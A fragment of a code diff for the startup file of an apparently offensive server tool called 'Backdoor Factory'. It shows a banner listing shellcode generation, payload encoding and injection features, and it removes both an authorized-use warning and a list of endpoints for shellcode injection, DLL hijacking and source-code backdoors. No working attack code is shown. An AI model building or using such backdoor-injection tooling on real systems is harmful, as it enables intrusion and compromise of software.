+║   • Security Feature Identification                           ║
+║   • String Extraction                                         ║
+║   • Malicious Signature Detection                             ║
+║   • Shellcode Generation                                      ║
+║   • Payload Encoding (XOR, Base64, etc.)                      ║
+║   • Injection Technique Documentation                         ║
+║   • Simulation Engine                                         ║
+║   • Authentication Required                                   ║
+║   • Full Audit Logging                                        ║
+║                                                               ║
+║   Port: ${PORT}                                                  ║
+║   Status: Running ✅                                          ║
+║                                                               ║
 ╚═══════════════════════════════════════════════════════════════╝
-
-⚠️  WARNING: This tool is for AUTHORIZED security testing only.
-    Unauthorized use is illegal and unethical.
 `);
 
-const server = serve({
-  port: PORT,
-  fetch: handleRequest
-});
+logger.info('Backdoor Factory started', { port: PORT, mode: 'REAL' });
 
-console.log(`✅ Backdoor Factory server running on http://localhost:${PORT}`);
-console.log(`📡 API Health Check: http://localhost:${PORT}/api/health`);
-console.log(`📋 Available endpoints:`);
-console.log(`   GET  /api/health           - Service health check`);
-console.log(`   GET  /api/formats/list     - Supported binary formats`);
-console.log(`   GET  /api/payloads/library - Payload templates`);
-console.log(`   POST /api/analyze/binary   - Binary structure analysis`);
-console.log(`   POST /api/inject/shellcode - Shellcode injection`);
-console.log(`   POST /api/inject/dll       - DLL hijack generation`);
-console.log(`   POST /api/inject/source    - Source code backdoor`);
-console.log(`   POST /api/generate/payload - Payload generation`);
-console.log(`   POST /api/obfuscate/binary - Binary obfuscation`);
-console.log(`   POST /api/verify/integrity - Integrity verification`);
+export { server };
